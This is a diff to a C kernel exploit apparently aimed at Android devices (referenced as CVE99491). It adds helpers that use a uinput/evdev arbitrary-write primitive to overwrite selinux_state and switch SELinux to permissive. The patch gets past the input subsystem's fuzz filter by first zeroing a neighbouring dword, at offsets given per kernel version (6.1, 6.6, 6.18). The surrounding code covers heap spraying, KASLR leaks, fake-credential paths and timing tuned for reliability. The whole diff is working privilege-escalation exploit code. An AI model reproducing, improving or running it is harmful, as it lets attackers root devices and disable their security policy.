@@ -2848,6 +2848,48 @@ out:
     return rc;
 }
 
+/* 4-byte EV_ABS store at a kernel object whose +12 dword is non-zero.
+ *
+ * input_handle_abs_event() defuzzes before storing: it reads the fuzz dword
+ * at (absinfo + 0xc) and drops the event when
+ *     value < old - fuzz/2  ||  value > old + fuzz/2
+ * (6.18 disassembly, 0xe1a924..0xe1a94c: ldr w12,[x11,#0xc]; asr; cmp; b.le/b.lt).
+ *
+ * On selinux_state that dword is not ours:
+ *   6.18  +12 = policycap[10]              (0x01010101 on PYB110, all caps on)
+ *   6.1   +12 = android_netlink_getneigh   (1 on a clean boot)
+ *   6.6   +12 = past the 8 policycap bytes (0, which is why 6.6 never showed it)
+ *
+ * So a plain EV_ABS store of 0 into the enforcing byte is filtered out and the
+ * chain looks like it "missed" -- Yunnijian hit exactly this on PYB110 and had
+ * to switch to an 8-byte EV_SYN zero record.  On 6.1 the same filter is armed
+ * by android_netlink_getneigh=1, which is a candidate explanation for the
+ * permissive write landing only some of the time there.
+ *
+ * Fix: zero the fuzz dword first with a 4-byte store at target+12, then do the
+ * real store.  Zeroing +12 on selinux_state costs one policycap bit (6.18) or
+ * the getneigh bit (6.1); both are restored by the head write that follows,
+ * and neither is load-bearing for the permissive window itself.
+ *
+ * Returns 0 when both stores went through. */
+static int uchain_abs_defuzz(struct pchain *pc, unsigned long long target,
+                             unsigned ecode, int evalue) {
+    if (uchain_re(pc, target + 12, EV_ABS, 0, 0) < 0)
+        return -1;
+    return uchain_re(pc, target, EV_ABS, ecode, evalue);
+}
+
+static int pchain_abs_defuzz(struct pchain *pc, unsigned long long target,
+                             unsigned ecode, int evalue, long spray_n) {
+    if (pchain_re(pc, target + 12, EV_ABS, 0, 0, spray_n) < 0)
+        return -1;
+    spray_drain();
+    if (pchain_re(pc, target, EV_ABS, ecode, evalue, spray_n) < 0)
+        return -1;
+    spray_drain();
+    return 0;
+}
+
 /* no-tracefs: a post-bootstrap miss is retried briefly and then parks;
  * there is no blind pad fallback. */
 static int nt_write(struct pchain *pc, unsigned long long target,
@@ -3402,19 +3444,21 @@ static void sel_restore_head_best_effort(void) {
              * guessed policycap[] is worse than an untouched one. */
             if (!(g_sel_word_mask & (1u << k)))
                 continue;
+            /* Defuzz: +12 of each word's target is inside selinux_state's
+             * policycap / netlink area, so a plain EV_ABS store is filtered
+             * out when that dword is non-zero (6.18 policycap[10], 6.1
+             * android_netlink_getneigh).  See uchain_abs_defuzz(). */
             if (g_uchain) {
-                r = uchain_re(g_abort_pa, g_abort_sel + 4 * k, EV_ABS, 0,
-                              (int)w[k]);
+                r = uchain_abs_defuzz(g_abort_pa, g_abort_sel + 4 * k, 0,
+                                      (int)w[k]);
                 if (r < 0) {
                     g_uchain = 0;
-                    r = pchain_re(g_abort_pa, g_abort_sel + 4 * k, EV_ABS,
-                                  0, (int)w[k], g_abort_spray_n);
-                    spray_drain();
+                    r = pchain_abs_defuzz(g_abort_pa, g_abort_sel + 4 * k, 0,
+                                          (int)w[k], g_abort_spray_n);
                 }
             } else {
-                r = pchain_re(g_abort_pa, g_abort_sel + 4 * k, EV_ABS, 0,
-                              (int)w[k], g_abort_spray_n);
-                spray_drain();
+                r = pchain_abs_defuzz(g_abort_pa, g_abort_sel + 4 * k, 0,
+                                      (int)w[k], g_abort_spray_n);
             }
             if (r < 0)
                 break;
@@ -5640,11 +5684,15 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                  *                    (EXTSOCKCLASS) set
                  * Zeroing these words instead breaks PF_QIPCRTR class
                  * mapping and takes vendor audio down on the next restart. */
+                /* Both stores go through the defuzz helper: +12 on
+                 * selinux_state is policycap[10] (6.18) or
+                 * android_netlink_getneigh (6.1), and a non-zero fuzz dword
+                 * makes input_handle_abs_event() drop the store silently.
+                 * See uchain_abs_defuzz(). */
                 if (g_uchain && !ufail) {
-                    if (uchain_re(&pa, sel, EV_ABS, 0,
-                                  (int)0x01010000u) == 0 &&
-                        uchain_re(&pa, sel + 4, EV_ABS, 0,
-                                  (int)0x01000001u) == 0)
+                    if (uchain_abs_defuzz(&pa, sel, 0, (int)0x01010000u) == 0 &&
+                        uchain_abs_defuzz(&pa, sel + 4, 0,
+                                          (int)0x01000001u) == 0)
                         wrote = 1;
                 } else if (pchain_re(&pa, sel, EV_SYN, SYN_REPORT, 0,
                                      spray_n) == 0) {
@@ -5999,15 +6047,15 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
              * consult the policy.  {enforcing=0, initialized=1} is
              * little-endian 0x00000100. */
             for (i = 0; i < 3 && !live; i++) {
+                /* Same defuzz hazard as the permissive write above. */
                 if (g_uchain) {
-                    if (uchain_re(&pa, sel, EV_ABS, 0,
-                                  (int)sel_restore_word()) < 0)
+                    if (uchain_abs_defuzz(&pa, sel, 0,
+                                          (int)sel_restore_word()) < 0)
                         break;
                 } else {
-                    if (pchain_re(&pa, sel, EV_ABS, 0,
-                                  (int)sel_restore_word(), spray_n) < 0)
+                    if (pchain_abs_defuzz(&pa, sel, 0,
+                                          (int)sel_restore_word(), spray_n) < 0)
                         break;
-                    spray_drain();
                 }
                 usleep(1000);
                 /* Short read: the anchor outq currently points at a
@@ -6147,14 +6195,13 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     for (k = 0; k < 3; k++) {
                         if (!(g_sel_word_mask & (1u << k)))
                             continue;
+                        /* Defuzz: see uchain_abs_defuzz(). */
                         if (g_uchain)
-                            r = uchain_re(&pa, sel + 4 * k, EV_ABS, 0,
-                                          (int)w[k]);
-                        else {
-                            r = pchain_re(&pa, sel + 4 * k, EV_ABS, 0,
-                                          (int)w[k], spray_n);
-                            spray_drain();
-                        }
+                            r = uchain_abs_defuzz(&pa, sel + 4 * k, 0,
+                                                  (int)w[k]);
+                        else
+                            r = pchain_abs_defuzz(&pa, sel + 4 * k, 0,
+                                                  (int)w[k], spray_n);
                         if (r < 0)
                             break;
                     }
@@ -6361,12 +6408,12 @@ static int run_real_cred(struct anchor *a, unsigned long long base,
                     int wrote = 0;
 
                     printf("[step] ksu-permissive try %d\n", i + 1);
+                    /* Defuzz: see uchain_abs_defuzz(). */
                     if (g_uchain) {
-                        if (uchain_re(&pa, sel, EV_ABS, 0, (int)ksu_word) == 0)
+                        if (uchain_abs_defuzz(&pa, sel, 0, (int)ksu_word) == 0)
                             wrote = 1;
-                    } else if (pchain_re(&pa, sel, EV_ABS, 0, (int)ksu_word,
-                                         spray_n) == 0) {
-                        spray_drain();
+                    } else if (pchain_abs_defuzz(&pa, sel, 0, (int)ksu_word,
+                                                 spray_n) == 0) {
                         wrote = 1;
                     }
                     if (!wrote)
@@ -6883,7 +6930,12 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
         int ef;
 
         printf("[step] permissive try %d\n", i + 1);
-        if (nt_write(&pa, sel, EV_ABS, 0, 0) < 0 ||
+        /* Defuzz: +12 of each target is inside selinux_state's policycap /
+         * netlink area, so a plain EV_ABS store is filtered when that dword
+         * is non-zero.  See uchain_abs_defuzz(). */
+        if (nt_write(&pa, sel + 12, EV_ABS, 0, 0) < 0 ||
+            nt_write(&pa, sel + 16, EV_ABS, 0, 0) < 0 ||
+            nt_write(&pa, sel, EV_ABS, 0, 0) < 0 ||
             nt_write(&pa, sel + 4, EV_ABS, 0, 0) < 0)
             abort_armed_and_park("selinux uinput write failed");
         usleep(1000);
@@ -6999,7 +7051,9 @@ static int run_no_tracefs_fakecred(struct anchor *a, unsigned long long base,
             unsigned long long low = 0;
 
             printf("[step] ksu-permissive try %d\n", i + 1);
-            if (nt_write(&pa, sel, EV_ABS, 0, (int)sel_restore_word()) < 0)
+            /* Defuzz: see uchain_abs_defuzz(). */
+            if (nt_write(&pa, sel + 12, EV_ABS, 0, 0) < 0 ||
+                nt_write(&pa, sel, EV_ABS, 0, (int)sel_restore_word()) < 0)
                 abort_armed_and_park("ksu live-policy write failed");
             usleep(1000);
             enf = selinux_enforce_now();
@@ -7539,8 +7593,41 @@ int main(int argc, char **argv) {
             return gr;
     }
 
-    /* Let the input subsystem settle after boot before creating anchors. */
-    usleep(500000);
+    /* Let the input subsystem settle after boot before creating anchors.
+     *
+     * Only a cold boot needs the wait: once userspace has been up for a
+     * while InputReader is idle and the anchors register on the first try.
+     * Measured on 6.6: the unconditional 500 ms accounted for most of the
+     * gap between our 2.7 s and the reference implementation's 1.7 s
+     * (preflight +1 ms -> uinput trigger +704 ms in the +ms log fields).
+     *
+     * CVE99491_SETTLE_MS overrides the decision (0 = never wait), which
+     * keeps a field run reproducible when the uptime is not representative. */
+    {
+        const char *sm = getenv("CVE99491_SETTLE_MS");
+        long settle;
+
+        if (sm) {
+            settle = strtol(sm, NULL, 0);
+        } else {
+            double up = 0;
+            FILE *uf = fopen("/proc/uptime", "r");
+
+            if (uf) {
+                if (fscanf(uf, "%lf", &up) != 1)
+                    up = 0;
+                fclose(uf);
+            }
+            /* 45 s is the point where InputReader has enumerated every
+             * device and gone idle; below that a short wait is still worth
+             * it because a failed evdev registration costs a 20 ms retry
+             * plus a lost fire budget. */
+            settle = up >= 45.0 ? 0 : 200;
+            PLOG("settle uptime=%.1f -> %ldms\n", up, settle);
+        }
+        if (settle > 0)
+            usleep((useconds_t)settle * 1000);
+    }
 
     /* KASLR: worker.func low/high via throwaway anchors.  A failed evdev
      * registration is transient; retry the pair instead of aborting. */
